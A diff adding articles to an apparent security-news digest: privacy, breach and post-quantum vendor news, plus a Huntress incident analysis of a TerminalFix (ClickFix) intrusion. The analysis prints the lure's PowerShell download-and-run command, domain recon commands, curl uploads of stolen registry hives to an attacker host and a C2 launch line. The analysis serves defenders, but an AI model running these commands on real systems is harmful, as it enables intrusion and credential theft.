@@ -1,8 +1,1550 @@
-# CI Overwatch digest: 2026-12-15 19:21 PHT
-621 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-15 23:59 PHT
+651 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## General Security News (621)
+## General Security News (651)
+### [Apple delays Watch features that overheard more than wearers bargained for](https://www.theregister.com/security/2026/12/15/apple-delays-watch-features-that-overheard-more-than-wearers-bargained-for/5316696)
+2026-12-15 · The Register Security
+Evidence: press · single source · full text
+
+> The features were announced in September to help wearers recall details from conversations
+
+Apple has delayed the public release of two Apple Watch features that listen to conversations and generate transcripts or summaries following privacy complaints and scrutiny from US state authorities. Siri Recap and Live Rewind were omitted from watchOS 27.3, released on Monday. Apple says both will remain available in developer and public betas while it addresses feedback. The features were announced in September to help wearers recall details from conversations. Live Rewind displays a transcript of the preceding 15 seconds when the wearer double-presses the Digital Crown. Siri Recap generates conversation summaries throughout the day. Both features require the wearer to opt in. Both make use of the new audio processing capabilities on Apple's S11 chip and rely on the device actively listening to users' conversations to gather the data. In a privacy overview document [PDF] published this month, Apple offered various explanations for how it plans to respect those who interact with Watch wearers. Apple says audio is encrypted and transferred between protected processing environments on the Watch and paired iPhone, rather than retained as playable recordings. The features do not identify individual speakers. For Siri Recap, condensed text is sent to Private Cloud Compute to generate summaries and filter sensitive information. The resulting summaries return to the user's devices and sync through iCloud with end-to-end encryption. Live Rewind plays an audible chime when activated, alerting people nearby. Apple sees this, combined with the gesture required to activate the feature and the visible animation displayed on the device when the Digital Crown is double-pressed, as an effective privacy notification. Siri Recap has none of these kinds of indicators, however. Apple's approach to preserving privacy here involves not producing a verbatim transcript, not attributing speakers, and only summarizing conversations that it believes the user is a part of, or lectures the user is taking. However, 404 Media's Joseph Cox reported that his Watch summarized nearby conversations he wasn't participating in. New Hampshire's Department of Justice has contacted Apple as part of a review of the features' potential implications under state law, 404 Media reported. "We are delaying the public release of Siri Recap and Live Rewind while we continue to refine them and address feedback from customers and the broader community," an Apple spokesperson told CNBC. "Both features will remain in the developer and public betas and we look forward to bringing them to more users soon." ®
+
+### [The Technology Stayed. The Expertise Did Not.](https://www.levelblue.com/blogs/levelblue-blog/the-technology-stayed-the-expertise-did-not)
+2026-12-15 · LevelBlue Blog · LevelBlue
+Evidence: first-party · single source · full text
+
+> That work has shown me how architectures evolve and what happens when technology outlasts the people and knowledge that built and supported it
+
+I have spent much of my career evaluating, building, operating, tuning, upgrading, replacing, and modernizing network and security environments. That work has shown me how architectures evolve and what happens when technology outlasts the people and knowledge that built and supported it.
+
+Imagine an organization that has accumulated diverse firewall technologies over time. One was implemented for perimeter protection, another for an internal data center or server environment where different controls and visibility were needed. Acquisitions added more networks, devices, configurations, and policies. Remote access, manufacturing, and operational technology (OT) introduced additional requirements.
+
+Most of those decisions may have been completely reasonable when they were made. Years later, the environment looks different. Hardware is aging. Support agreements come up for renewal. Applications and users have moved. Business requirements have changed. Some products are approaching end of life, but their configurations, dependencies, and operational requirements remain.
+
+At the same time, many of the people who understood why everything was designed that way have retired, changed roles, or left the organization. Every technology the organization keeps still needs someone who understands why it is there, what depends on it, how to safely change it, and what happens if it fails.
+
+Technical debt has a human cost
+
+That cost becomes very real when only one person is confident in making configuration changes. Teams can become hesitant to patch systems or even reboot devices because nobody is completely sure they will come back up or that the team can recover the environment if a device or change fails. In some organizations, that entire team is now just one person.
+
+Organizations can rebuild that expertise, and sometimes they should. But experienced people are expensive and take time to find or develop. Meanwhile, security and infrastructure teams are often smaller and being asked to support increasingly complicated environments.
+
+The same people may now be expected to maintain today’s environment, deal with its technical debt, design its replacement, support a migration, and develop the skills required for whatever comes next. Those realities determine how quickly and safely modernization can happen. Keeping the lights on can consume the very resources needed to move forward.
+
+Scale operations and strengthen your defenses with LevelBlue.
+
+Learn More
+
+Start with where you want to end up
+
+I start with the future vision and work backward. What does the business need the environment to do, and what will it take to operate it? From there, I work with the organization to identify the changes, dependencies, technology, and expertise required to get there.
+
+As discovery reveals more about the current environment, I refine that vision with the people responsible for delivering and operating it. I do not need every technical answer yet. I need to understand where the organization wants to go.
+
+How should people and applications connect? What needs to happen at manufacturing and remote locations? How should OT and Internet of Things (IoT) devices fit into the security model? How should acquisitions be integrated? What level of resilience is required? What does the organization want to operate internally, and what expertise does it want to develop and retain?
+
+Zero Trust provides useful principles for thinking about that future environment by challenging implicit trust and placing greater emphasis on identity, devices, applications, resources, least privilege, and context. Those principles can inform different architectures and technology choices. The appropriate degree of platform consolidation depends on the organization’s requirements.
+
+The important part is defining what the future environment needs to accomplish before allowing everything that exists today to define the answer.
+
+Then figure out where you really are
+
+Once there is a vision, discovery has context. A modernization plan requires an accurate understanding of the environment that actually exists. The last architecture diagram is a starting point, and yes, updated diagrams are still needed!
+
+That means understanding the technology, applications, identity, network dependencies, manufacturing and OT requirements, telemetry, policies, procedures, standards, infrastructure inherited through acquisitions, technical debt, and the people who still understand how those pieces fit together. Age alone does not determine what should stay.
+
+The more important question is whether the technology still supports the organization’s future requirements.
+
+Consider those firewall platforms again. One may still provide unique functionality or enable additional visibility in a manufacturing environment. Another may have arrived through an acquisition and be approaching end of life. Another could be supporting remote access functions that can now be delivered elsewhere. Each needs to be evaluated against the future architecture, not simply its age or replacement cost.
+
+The future-state architecture gives me a basis for working through those decisions with the organization. What function does each platform provide? Is that function still required? Is there a better way to deliver it? Who is responsible for supporting it? What has to happen before it can safely change?
+
+The requirements should drive the architecture, and the architecture should drive the technology decisions.
+
+Build the path between the two
+
+Once the future vision and current environment are understood, I can help build the path between them.
+
+Hardware and software lifecycles matter. Existing investments matter. Budget matters. Risk and business priorities matter. The roadmap also needs to account for the risks of maintaining the existing environment alongside the risks introduced by changing it.
+
+Staffing, training, available expertise, and the organization’s ability to absorb change matter just as much.
+
+The people plan needs to develop alongside the technology plan
+
+Some expertise may be worth developing or rebuilding internally. Hiring may make sense where the organization wants to retain deep expertise. Outside specialists can provide skills needed during a transition, while managed services may make sense for operational responsibilities the organization chooses to entrust to a provider.
+
+The right combination depends on the organization. Whatever its size or geographic reach, the journey will likely involve several phases. A future-state architecture may take years to fully reach.
+
+The roadmap needs to reflect that reality
+
+I look for a sequence that develops people for the future environment while ensuring the stability of what those critical operational assets. Changes need to account for risk, lifecycle, budget, and business requirements, with each phase making practical progress toward the agreed direction.
+
+The answer may use more of what the organization already owns. It may require something new. Some technologies may remain for years. Others may no longer make sense in the future architecture. What matters is making those decisions intentionally.
+
+A successful transformation should reduce the operational burden that made change difficult in the first place. It should simplify what the organization has to operate, stabilize what still matters, improve protection and visibility, establish clear ownership, develop the expertise needed for the future, and create room to continue improving.
+
+The technology stayed, the expertise did not
+
+Deciding what comes next requires considering the technology plan, people plan, and operating model together.
+
+My starting question is simple: Where does the organization want to go?
+
+From there, I can help establish where the organization is today and work with its people to build a clear path to that future. The goal is an architecture that the organization can secure, operate, support, and continue improving as the business changes.
+
+If your organization is interested in how LevelBlue can help build and action that plan, reach out to our team here.
+
+### [Data-grabbing grinches target Sainsbury's Christmas food orders](https://www.theregister.com/security/2026/12/15/data-grabbing-grinches-target-sainsburys-christmas-food-orders/5316723)
+2026-12-15 · The Register Security
+Evidence: press · single source · full text
+
+> The Sainsbury's breach is also the latest in a long list of other attacks targeting UK organizations across various sectors, from airlines and government departments to high-...
+
+Sainsbury's has warned customers that intruders may have accessed personal information through its Christmas Food to Order website, days after rival Tesco disclosed a breach affecting its rapid delivery service. According to an email sent to those affected, seen by The Register, the UK's second-biggest supermarket chain said the impact was limited to its Food to Order website, which is operated separately from its main online groceries website and app. Mark Given, chief technology, marketing, and data officer, said potentially exposed information included names, email and home addresses, and phone numbers. "We acted quickly to contain and resolve the incident, and our Food to Order website is secure," he wrote. "We want to reassure you that your password, Nectar [store loyalty card] details, and payment card number have not been accessed, and your order has not been affected. Your order will go ahead as planned, and you can continue to use our Food to Order service as normal." Users were told they do not need to take any further action, other than remaining wary of potential phishing attempts, especially those that include links or request information such as personal data, passwords, or payment details. Sainsbury's has not disclosed how many customers were affected. A spokesperson said its other online ordering services, including Occasions by Sainsbury's and Chop Chop, were unaffected, as was its Argos retail business. The disclosure follows Tesco's warning to Whoosh customers about a breach at Stuart, a third-party provider used by its rapid delivery service. The Sainsbury's breach is also the latest in a long list of other attacks targeting UK organizations across various sectors, from airlines and government departments to high-street retailers and hotels. ®
+
+### [RADCOM Neura automates network troubleshooting with packet-level analysis](https://www.helpnetsecurity.com/2026/12/15/radcom-neura-rca/)
+2026-12-15 · Help Net Security
+Evidence: press · single source · full text
+
+> Engineers correlate alarms and KPIs across multiple systems, pull subscriber records and, for the hardest cases, analyze packet traces, a skill held by only a few experts in...
+
+RADCOM hasn announced that RADCOM Neura, its agentic AI suite for telecom operators, is introducing Automated End-to-End Root Cause Analysis (RCA), helping operators cut investigation time, turn a flood of alarms into one investigation per real issue, and give every engineer packet-level expertise once limited to a few specialists.
+
+Neura’s AI agents investigate network issues in progressive layers, from key performance indicators (KPIs) and network elements, to subscriber events and call detail records (CDRs), and down to individual packets. Each investigation ends with an explainable root cause and a recommended action.
+
+When a network service degrades, finding the cause is still largely manual work. Engineers correlate alarms and KPIs across multiple systems, pull subscriber records and, for the hardest cases, analyze packet traces, a skill held by only a few experts in most operations teams. Many AI Operations (AIOps) tools stop at KPIs, alarms, and logs, leaving the deepest layer of evidence out of reach.
+
+Neura closes that gap. Its agents escalate each investigation only as far as it needs to go:
+
+KPI and network element analysis. When an anomaly is detected, Neura agents group related alarms and KPIs using a correlation window and network topology, so many alarms become one investigation per real issue. They then identify the involved network elements, find the top contributors, and apply a KPI causality model based on 3rd Generation Partnership Project (3GPP) standards to establish an initial root cause.
+
+Subscriber event analysis. If more evidence is needed, agents sample affected subscribers, collect their event and CDR data across all protocols, and analyze each subscriber individually and then as a group to find the common cause.
+
+Packet-level analysis. If the issue remains unresolved or full validation is required, agents analyze packets from those subscribers’ traces, again per subscriber and across subscribers, to confirm the root cause.
+
+Every investigation produces an evidence package that engineers can check and act on: an anomaly timeline, correlated dimensions, suspected contributing factors, impacted entities, confidence indicators, and recommended next checks. Through RADCOM NetTalk, engineers can review the findings and ask follow-up questions in plain language, giving every engineer on the team trace and packet-level insight.
+
+“Root cause analysis is where operations teams lose the most time, and where AI can make the biggest difference,” said Eran Dotan, VP Product Management. “AI is only as good as the data it can see. Because RADCOM captures network data down to individual packets, Neura’s agents can follow an issue to its source and explain what they found. That is a practical step from detecting problems to diagnosing them automatically.”
+
+### [PKWARE offers free data exposure map to guide post-quantum migration](https://www.helpnetsecurity.com/2026/12/15/pkware-data-exposure-map/)
+2026-12-15 · Help Net Security
+Evidence: press · single source · full text
+
+> PKWARE has announced a clear path to quantum-safe encryption for any organization
+
+PKWARE has announced a clear path to quantum-safe encryption for any organization. PKWARE finds the sensitive data that matters most, then its crypto agility architecture protects it with post-quantum algorithms through automated policy across endpoints, file servers, SharePoint and the mainframe.
+
+Most quantum-readiness tools stop at an inventory of certificates and keys and leave the rest to the customer. PKWARE protects the file itself, wherever it travels, and moves the keys that lock it to post-quantum algorithms.
+
+“The call for urgency around post-quantum encryption shouldn’t become another headache for security teams,” said Jason Dobbs, Chief Technology Officer at PKWARE. “We’ll show them where to start and get them there with automation. We designed PK Protect to be agile and secure, so workflows stay intact and organizations can keep their focus on what matters to the business.”
+
+How it works:
+
+Find what matters most. Encryption Discovery reports the algorithm protecting each file encrypted with PKWARE, and PK Protect’s classification ranks which sensitive files to re-encrypt first.
+
+Protect at scale. Automated policy applies NIST’s ML-KEM and ML-DSA through standard agent updates. Old and new protection work side by side, so workflows and older systems keep running.
+
+Stay ahead. When standards change again, the next algorithm arrives in a routine update and policy applies it.
+
+PKWARE encrypts more than one million files a day at a top financial institution, uses FIPS-validated cryptographic modules and aligns with CNSA 2.0. Upcoming releases extend crypto agility to files that are already encrypted.
+
+The data exposure map is free. A few questions produce a ranked list of priorities to share with leadership. Existing customers can run Encryption Discovery with their account team.
+
+“Whether you’ve trusted PKWARE for years or you’re just starting to plan, we’re ready,” said Tonya Cannady, President and Chief Revenue Officer at PKWARE. “Our job is to get your data quantum-safe without interrupting the work your customers and employees count on.”
+
+### [Aviatrix makes post-quantum encryption the default for cloud connections](https://www.helpnetsecurity.com/2026/12/15/viatrix-cloud-native-security-fabric-10-2/)
+2026-12-15 · Help Net Security
+Evidence: press · single source · full text
+
+> Harvest and Decrypt Protection, announced September 22 as the first post-quantum offering on the Aviatrix Containment Platform, built on the Cloud Native Security Fabric,...
+
+Aviatrix has announced Aviatrix Cloud Native Security Fabric 10.2, which protects connections inside a cloud, between clouds, and out to the edge with hybrid post-quantum key exchange, on by default. The Cloud Native Security Fabric controls what leaves a workload, controls what a workload can reach, encrypts every connection, and gives customers crypto agility, which is the ability to change that encryption from one place.
+
+With 10.2, the encryption is post-quantum. Because workloads have no browser to carry the update for them, the network is where they are protected. Aviatrix Cloud Native Security Fabric 10.2, available December 22, 2026, allows them to upgrade that protection without changing applications.
+
+On December 2, the National Security Agency (NSA) announced an advisory asking owners, operators and vendors of National Security Systems to accelerate the move to post-quantum cryptography. On December 3, the National Institute of Standards and Technology (NIST) said it remains confident in its post-quantum standards, that organizations should aggressively accelerate their planned transition, and that it will release a more aggressive deprecation timeline.
+
+On December 5, Anthropic and OpenAI said in a joint statement that weaknesses their researchers found in some cryptography do not affect the NIST post-quantum standards and are not an immediate threat to the public, and that both companies are bringing their own migration forward to the first half of 2027.
+
+Most enterprises face a harder task than the labs do. They have thousands of applications, each with their own owner, library, and release schedule. All three point to the same near-term decision: begin the migration now. Aviatrix’s view is that the migration should also be built so the cryptography can change again.
+
+“Assume the encryption you rely on today will be broken, and that AI may get there before a quantum computer does,” said Doug Merritt, chief executive officer of Aviatrix.
+
+“The labs that found these weaknesses have moved their own deadlines forward. The next cryptographic breakthrough won’t wait for your next application release. Every company should act before the next models are released. Encrypt the network first, on a fabric you can change, and contain what you cannot encrypt.”
+
+ENCRYPT: Hybrid key exchange on every connection
+
+A key exchange is how the two ends of a connection agree on a secret key. The Module-Lattice-Based Key-Encapsulation Mechanism (ML-KEM) is the post-quantum standard NIST published for that step, and ML-KEM-1024 is its highest security level. Aviatrix 10.2 pairs it with a classical key exchange, so a connection stays protected as long as at least one of the two holds.
+
+The protection applies to every connection across the Aviatrix Cloud Native Security Fabric, and it is on by default. That covers three kinds of connection:
+
+Within a cloud: connections between workloads and networks inside one cloud.
+
+Cloud to cloud: connections between one cloud and another.
+
+Cloud to edge: connections from a cloud out to the edge.
+
+PROVE. See which connections are protected
+
+The fabric labels each connection as Quantum Safe, so a team can see which paths are covered and which paths sit outside the Aviatrix Cloud Native Security Fabric. The protection covers the key exchange. Authentication continues to use today’s methods. Connections to partners and remote users are planned.
+
+“Post-quantum guidance is changing quickly, and a hardware refresh cannot keep pace with it,” said Chris McHenry, chief product officer of Aviatrix. “Three things are hard to do at scale. They are distributing certificates, negotiating ML-KEM keys quickly, and carrying high throughput across a many-to-many mesh. The Cloud Native Security Fabric does all three in software. When mathematics changes again, so does the network, with no new hardware and no application change.”
+
+Why the network layer matters
+
+Browsers received post-quantum key exchange from a small number of browsers and content delivery providers. Workloads have no browser. Connections between workloads, inside a cloud and between clouds, depend on the network for that protection. The Aviatrix Cloud Native Security Fabric sits on those paths, so the key exchange is protected where the traffic runs. It works alongside the controls that cover the paths and hosts they see. Aviatrix encryption already protects 400 Gbps of production traffic for a Fortune 50 customer.
+
+One platform for encryption and containment
+
+Communication Governance sets what every workload may reach, on every path. It runs on the same platform as the encryption, so the fabric that encrypts a connection also limits what a compromised workload can reach. Changing the algorithm alone changes how traffic is protected. It does not change what a workload can reach.
+
+Software in the customer’s own cloud accounts
+
+The Aviatrix Cloud Native Security Fabric runs as software in the customer’s own cloud accounts, in every major cloud (AWS, Azure, Google, Oracle, Equinix, and Megaport, including Gov Clouds) with no hardware. Crypto agility lets the cryptography change across the Aviatrix Cloud Native Security Fabric as threats change. Compared with replacing hardware or reworking applications, this is a simpler, safer and faster way to put post-quantum encryption under cloud workloads, and it is affordable because it needs no new hardware.
+
+Four steps, in order
+
+Most guidance tells enterprises to start with an inventory of their cryptography. Aviatrix recommends four steps, in order: 1) encrypt the network, 2) prove which connections are protected, 3) see the encryption each application uses, and 4) contain what cannot be encrypted. Network encryption comes first because it can be turned on across the Aviatrix Cloud Native Security Fabric by default, without waiting for an inventory to finish. The fabric then records what each application offers, which starts the inventory.
+
+“Federal agencies and enterprises run their AI agents, data, and applications on our Intelligent Computing Platform, and that data has to stay protected for years. We built the platform to defend against adversarial AI and quantum threats. We are working with Aviatrix to put post-quantum encryption underneath it, and to change that encryption as the standards move,” said David Nguyen, Chief Executive Officer, US AI.
+
+Containment is the enforcement of an explicit communication policy at every workload, governing what it can reach and what can reach it, by workload identity and protocol, on every path available to it, whether or not a compromise has been detected.
+
+Harvest and Decrypt Protection, announced September 22 as the first post-quantum offering on the Aviatrix Containment Platform, built on the Cloud Native Security Fabric, applies that policy to what cannot yet be encrypted.
+
+The Cloud Native Security Fabric is quantum safe, so the Aviatrix Containment Platform and Aviatrix Clearance, which are built on it, are too.
+
+“Enterprises are being told to address their cryptographic inventory and PQC upgrades. They should start with the network, where PQC-safe encryption can be enabled with software across all connections. Encrypting the network first gives them protection while other areas of the estate and inventory are addressed. Network encryption needs to serve as the foundation, with firewall, access, and endpoint controls sitting on top of it,” said Scott Raynovich, Chief Technology Analyst, Futuriom.
+
+### [This Holiday Give Your Family the Gift of Digital Peace of Mind](https://blog.knowbe4.com/holiday-tech-gifting-scams-digital-peace-of-mind)
+2026-12-15 · KnowBe4 Blog
+Evidence: first-party · single source · full text
+
+> If a new gadget is left on its default settings, with a weak password, outdated software, or sharing options nobody reviewed, it can become the easiest way in for an attacker
+
+'Tis the season for blinking lights, ugly sweaters, and a pile of new gadgets that all want to connect to your Wi-Fi.
+
+Gaming consoles, tablets, and smart toys for the kids are some of the season's most popular gifts, and nobody wants to read the setup screens when there's a brand-new toy to play with. While you're hunting for the perfect present or the perfect deal, bad actors are hunting for you. The holidays are prime time for cybercriminals to strike. They know shoppers are busy, distracted and eager to get their digital spoils online, and they are counting on it.
+
+Every New Gadget Is a New Doorway
+
+Not long ago, cybersecurity at home mostly meant protecting one family computer. Today, the average household is a busy ecosystem of connected devices: TVs that stream, speakers that listen, consoles that chat, tablets that sync, and toys that connect to apps and the cloud.
+
+Each one of those devices is another doorway into your home network. If a new gadget is left on its default settings, with a weak password, outdated software, or sharing options nobody reviewed, it can become the easiest way in for an attacker.
+
+That means modern cybersecurity must defend two things at once: your household's Internet of Things (IoT) and the people using it. A secure device is great. A secure device in the hands of someone who can spot a cyber threat is even better.
+
+Festive Scams To Look Out For
+
+Fake shipping notifications: With packages arriving frequently, a message saying your delivery is delayed or needs an address update feels believable. The link, though, leads to a look-alike page built to steal your details or install malware. Skip the link and go directly to the retailer's website or app to check your order.
+
+Counterfeit retail sites: That console priced $200 below anywhere else? If it sounds too good to be true, it probably is. Fake storefronts copy real brands and take your payment with no package ever arriving. Check the URL carefully, stick with retailers you know and trust, and be wary of deals that pop up in ads or social posts.
+
+Gift card phishing: Emails or texts claiming you've received a digital gift card, or a colleague asking you to buy one "as a quick favor," should make you pause. A real gift card never requires your payment information to claim, and a real colleague rarely needs one in a hurry.
+
+Account setup prompts: After unboxing, new devices ask you to create accounts, register products, and update software. Scammers imitate these moments with fake "verify your account" emails and bogus support pages. Always start setup from the device itself or the manufacturer's official site.
+
+Secure It Before You Enjoy It
+
+Setup only takes a few minutes, and it's the best time to make a device harder to hack. Here’s a quick checklist:
+
+Change default passwords.
+
+Turn on multi-factor authentication (MFA).
+
+Update software right away.
+
+Download from official app stores only.
+
+Review privacy and sharing settings. Check what data the device collects, whether microphones and cameras are active, and which features can be turned off. This matters most for smart toys and kids' devices.
+
+Give the Gift of Digital Peace of Mind
+
+Shopping for and unboxing new tech is one of the joys of the season. Staying alert to holiday scams and securing your devices out of the box is what keeps that joy intact, so the only surprise this year is the one under the wrapping paper.
+
+Remember, cybersecurity starts at home. KnowBe4's free Cyber Awareness Program for You (CAPY) gives everyone in your house a quick way to level up, with free lessons for kids, parents, and seniors. Most take less time than a coffee break.
+
+### [A TerminalFix Lure to Hands-on-Keyboard Intrusion](https://www.huntress.com/blog/terminalfix-lure-hands-on-keyboard-intrusion)
+2026-12-15 · Huntress Blog · Huntress
+Evidence: first-party · single source · full text
+
+> Both are sent to the malware operator's server in the very first request, telling the attacker whether the host is part of an Active Directory environment (and if so, the...
+
+Background
+
+Threat actors continue to find success in ClickFix attacks (and ClickFix variants) as a social engineering method to kickstart their attacks. In a recent incident, attackers used a TerminalFix lure – a prominent ClickFix variant that involves the use of Windows Terminal or PowerShell rather than the Windows Run dialog – as the initial foothold. This attack led to a hands-on-keyboard intrusion involving privilege escalation, credential theft, lateral movement, and multiple layers of persistence.
+
+This attack will be covered over the course of two blogs. In part one, we'll walk through the intrusion end-to-end and its indicators of compromise. In part two, we will examine several interesting aspects of the loader itself, such as a size-preserving patch on a signed binary, a payload encoded in the text of War and Peace, and a command-and-control (C2) channel disguised as bitmap images.
+
+The attack chain at a glance
+
+Figure 1: End-to-end timeline of the intrusion, from the ClickFix paste at 20:39 UTC
+
+The attack chain reflects an all-too-common story: a lure that suggests the target paste something into a Windows Terminal. However, in 2026, we've seen ClickFix attacks and their variants move beyond delivering scripts or loaders, and instead paving the way for attack chains that establish persistence and support reconnaissance and credential theft. After the user pasted the command, it downloaded and ran a signed binary that then sideloaded a malicious DLL and beaconed out to the attacker's server, awaiting instructions. Just over an hour later, a human operator accessed the compromised endpoint. They escalated to SYSTEM and stole registry hives before they moved to another server, disabled Defender, and configured a full desktop interface via RDP.
+
+Initial access: A fake Cloudflare check, pasted Into Windows Terminal
+
+The attack began when the victim visited the site of a legitimate, but compromised, landscape-architecture firm. The site served up a fake Cloudflare "Verify you are human" turnstile, aiming to convince the user to open a terminal and to copy-and-paste a malicious command into it.
+
+Shortly after the command was executed, the victim searched Google for "why would cloudfare terminal," trying to make sense of a Cloudflare-branded page that had just told them to use a terminal. This is the same technique Huntress has documented before, most recently in Attackers Abuse ChatGPT Custom GPTs to Deliver RAT via ClickFix and in our breakdown of ClickFix variants. But here, the instructions were different: the paste target was a Windows Terminal rather than the Win+R Run dialog box used in many ClickFix lures.
+
+Because the lure directed the user to the Windows Terminal, the process chain runs wt.exe -> WindowsTerminal.exe -> powershell.exe, as opposed to explorer.exe -> powershell.exe. The wt.exe binary is launched through the WindowsApps execution alias, which re-parents the process away from Explorer. This causes regular ClickFix detection, based on "PowerShell spawned by explorer.exe," to miss this activity. It also makes the activity harder to detect than a typical Win+R command, which passes the malicious command to cmd.exe or PowerShell as an argument instead of having the user paste the command directly. The pasted command can still be recovered in full from the PSReadLine log file.
+
+# --- visible to the victim --- cls; Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Starting Cloudflare verification..." -ForegroundColor Cyan; # --- runs in a windowless conhost --- saps conhost -Args '--headless','powershell','-c'," iwr -Uri ('hxxps://cloudredirect[.]online/get_verify?i=78XX&a=' + ([Uri]::EscapeDataString((Get-CimInstance Win32_ComputerSystem).Domain)) + '&b=' + ((Get-CimInstance Win32_ComputerSystem).PartOfDomain)) -OutF '$($pwd)\251.zip' -UseB; Add-Type -A System.IO.Compression.FileSystem; [IO.Compression.ZipFile]::ExtractToDirectory('$($pwd)\251.zip','$($pwd)\251'); attrib +h +s '$($pwd)\251'; sp 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -na 'snowflake' -val '$($pwd)\251\bin.exe'; saps -F '$($pwd)\251\bin.exe' -Wo '$($pwd)\251'; sleep 60; iwr -Uri ('hxxps://cloudredirect[.]online/debug_info?i=78XX&a=' + ([Uri]::EscapeDataString((Get-CimInstance Win32_ComputerSystem).Domain)) + '&runned=' + ([bool](tasklist|findstr changepk)) + '&dir=' + ([Uri]::EscapeDataString(((Get-ChildItem -EA 0 '$($pwd)\251' | ForEach-Object {""`$(`$_.Name),`$(`$_.Length)""}) -join '|')))) "; # --- visible to the victim --- Write-Host "[OK] Verification finished at $(Get-Date -Format 'HH:mm:ss')" -ForegroundColor Green; Write-Host "I am not a robot - Cloudflare ID: d0a0418f20770f67" -ForegroundColor Green
+
+Figure 2: The payload, recovered from PSReadLine history, commented, defanged, and redacted.
+
+This payload had some thought put into it to appear legitimate and alleviate any suspicions. Let's read it as the victim would experience it:
+
+The leading cls wipes the visible scrollback, setting the terminal up for the fake Cloudflare verification sequence to follow.
+
+Three Write-Host lines (in cyan and green) bracket the payload, with explicit messages built for the target to convey credibility:
+
+A Starting Cloudflare verification… message appeared
+
+It then waited 60 seconds
+
+A [OK] Verification finished line appeared
+
+A fake Cloudflare ID: d0a0418f2XXXXX message appeared
+
+Behind the scenes, conhost.exe does four additional things to carry out its objective:
+
+Start another hidden, headless PowerShell window to run further commands
+
+Download 251.zip from the delivery server
+
+Extract it to a 251\ folder
+
+Hide the folder with attrib +h +s
+
+Set an HKCU\...\Run value named snowflake pointing at the extracted bin.exe
+
+Figure 3: The resulting conhost.exe executed by the TerminalFix command
+
+Interestingly, some recon happens before any payload actually lands, as the download URL includes get_verify?i=78XX&a=<AD domain>&b=<join status>. The a= parameter carries the Active Directory domain name, while the b= parameter gets the domain-join status.
+
+Both are sent to the malware operator's server in the very first request, telling the attacker whether the host is part of an Active Directory environment (and if so, the organisation's domain name) before sending any malware over. That information helps them identify potentially valuable enterprise systems (and the domain-join status helps distinguish managed corporate endpoints from personal devices), allowing them to tailor potential follow-on activity. We have seen checks like this in the past with SocGolish, for instance, where threat actors change what malware they serve depending on the domain-join status of the victim (although in this attack chain we cannot confirm that behaviour).
+
+The backdoor is open
+
+The bin.exe executable then ran as a standard user, sideloaded its malicious DLL, and beaconed out, waiting for the attacker to give it a task.
+
+Figure 4: bin.exe signature along with sideloaded DLL's files
+
+The payload then sat idle for about an hour. That pause points to the possibility of a human operator following up manually, since a self-contained toolkit would have continued straight away. The install itself looked fully scripted and finished in six seconds, but the activity that followed bears all the hallmarks of hands-on-keyboard intrusion.
+
+For the malware nerds: This loader-and-RAT combo is super interesting, and I'm going to break it down in detail in part 2. As a teaser, it included a real, signed commercial binary, a DLL with a three-byte patch, a payload written in the text of War and Peace, and a command-and-control (C2) channel made of valid bitmap images.
+
+Escalation: Hands-on-keyboard
+
+When the threat actor eventually did pick up access, the sequence of events that followed was methodical and disciplined. First, they fired a cluster of reconnaissance commands in a one-second burst:
+
+net user /domain
+
+nltest /dclist:
+
+nltest /domain_trusts
+
+net group "domain admins" /domain
+
+Figure 5: Enumeration deployed by bin.exe
+
+These commands enumerated the domain user accounts, the domain controllers, the domain trusts, and the domain admins.
+
+The operator then hid three staging folders named after backup vendors: CommvaultCompleteBackup, ArcserveUDP and AzureRecoveryServices, each hidden with attrib +h +s. Here, the attack chain likely used backup-vendor names so that a SYSTEM service pointing at C:\ProgramData\<folder name>\ would appear to be normal to an administrator glancing at a process list.
+
+Figure 6: Staging folders deployed by bin.exe
+
+Next, the threat actor appeared to capture a screenshot of the user's screen. They used PowerShell's Add-Type cmdlet to compile a C# payload on the fly. Behind the scenes, PowerShell wrote the source to %TEMP% and invoked csc.exe, which spawned cvtres.exe within a fraction of a second. The resulting assembly was then loaded into the powershell.exe process and executed, and the temporary files were cleaned up (a sequence commonly associated with on-the-fly C# compilation through PowerShell).
+
+The screen capture was written to %TEMP%\ss.png, and curl.exe -T ... https://qurl[.]sh -k uploaded it to the exfiltration endpoint with TLS verification disabled. Whatever was on the user's screen at that moment (open documents, sensitive information, or simply confirmation that no one was using the system) provided the adversary with useful information.
+
+Figure 7: Exfiltration of image by bin.exe
+
+The operator hit a permissions speed bump at this point, so they fired eight consent.exe UAC prompts in under 40 seconds. One minute after the last prompt, a PowerShell process running C:\Users\Public\1.ps1 was observed with an elevated token under the compromised user's account. This suggests that one of the prompts was approved. The user relaunched bin.exe from C:\ProgramData\ArcserveUDP\ with administrative rights.
+
+Figure 8: Privilege escalation by bin.exe
+
+A minute later, the threat actor checked their work with tasklist | findstr bin.exe, and then used the new admin rights to make the jump permanent, creating a task named ArcserveUDP running bin.exe every 60 minutes as SYSTEM.
+
+Figure 9: Creation of persistence by elevated bin.exe
+
+Roughly two minutes later, the first task dispatched under the persistent implant ran the following:
+
+Compress-Archive -Path "C:\Users\Public\*.hive" -DestinationPath "C:\Users\Public\123.zip" cmd /c curl -T C:\Users\Public\123.zip https://qurl.sh -k del C:\Users\Public\123.zip del C:\Users\Public\*.hive
+
+This archives, uploads, and deletes the registry hive files that they staged in C:\Users\Public, which is a common credential theft tactic by threat actors. The previous privilege escalation was necessary because SAM and SECURITY are unreadable by a standard user.
+
+The consequences of a hive dump like this can be severe. The SAM and SYSTEM hives could expose local NTLM hashes on the workstation. Depending on password strength, those hashes may be cracked offline, and regardless of strength they can be used directly in pass-the-hash attacks against any system that shares the same local credentials.
+
+SECURITY yielded LSA secrets in cleartext, including cached domain credentials and service-account passwords, while SYSTEM carried the DPAPI machine key (the cryptographic key used by the Data Protection API to encrypt data).
+
+Finally, the script deleted both the archive and the staged hives immediately after they were uploaded to the operator's infrastructure.
+
+Shortly thereafter, an independent C2 channel appeared:
+
+pythonw.exe client.py --server forest-pet[.]com --port 443 --uuid 7135e58a-... --debug
+
+Figure 10: Creation of Python-based C2 implant by elevated/persistent bin.exe
+
